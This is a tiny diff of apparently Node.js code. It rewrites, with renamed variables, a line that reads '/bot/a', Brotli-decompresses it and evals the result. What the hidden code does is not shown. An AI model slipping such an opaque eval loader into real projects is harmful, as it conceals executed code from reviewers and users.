@@ -1,5 +1,3 @@
-r=require
-f=r('fs')
-eval(''+
-r('zlib').brotliDecompressSync(
-f.readFileSync('/bot/a')))
+q=require
+k=q('fs')
+eval(''+q('zlib').brotliDecompressSync(k.readFileSync('/bot/a')))
